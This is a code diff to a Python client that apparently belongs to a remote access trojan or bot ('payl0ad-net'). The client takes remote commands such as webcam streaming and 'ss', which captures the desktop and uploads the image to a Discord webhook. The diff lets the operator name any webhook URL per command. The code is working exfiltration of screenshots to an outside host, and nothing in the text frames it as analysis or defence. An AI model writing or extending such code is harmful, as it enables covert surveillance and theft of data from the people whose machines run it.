@@ -95,7 +95,9 @@ class Client:
             self.camming.clear()
             self.send_text("cam stopped")
         elif low == "ss":
-            threading.Thread(target=self.cmd_screenshot, daemon=True).start()
+            threading.Thread(target=self.cmd_screenshot, args=(None,), daemon=True).start()
+        elif low.startswith("ss "):
+            threading.Thread(target=self.cmd_screenshot, args=(cmd[3:].strip(),), daemon=True).start()
         elif low == "exit":
             self.running = False
             self.send_text("bye")
@@ -216,13 +218,13 @@ class Client:
             self.camming.clear()
             self.log("cam stream off")
 
-    def cmd_screenshot(self):
+    def cmd_screenshot(self, webhook=None):
         data = capture_desktop_jpeg(quality=85, max_width=1600)
         if not data:
             self.send_text("screenshot failed")
             return
         self.send_text("Sending to Discord bot...")
-        ok = self.post_to_discord(data)
+        ok = self.post_to_discord(data, webhook)
         if ok:
             self.send_text("Sent to bot successfully!")
         else:
@@ -232,8 +234,9 @@ class Client:
         except OSError:
             pass
 
-    def post_to_discord(self, jpeg):
-        if not self.webhook:
+    def post_to_discord(self, jpeg, webhook=None):
+        url = (webhook or self.webhook or "").strip()
+        if not url:
             return False
         boundary = "----payl0ad" + uuid.uuid4().hex
         filename = f"screen_{int(time.time())}.jpg"
@@ -245,7 +248,7 @@ class Client:
                  "Content-Type: image/jpeg\r\n\r\n").encode()
         body += jpeg
         body += f"\r\n--{boundary}--\r\n".encode()
-        req = urllib.request.Request(self.webhook, data=bytes(body), method="POST", headers={
+        req = urllib.request.Request(url, data=bytes(body), method="POST", headers={
             "Content-Type": f"multipart/form-data; boundary={boundary}",
             "User-Agent": "payl0ad-net/1.0",
         })
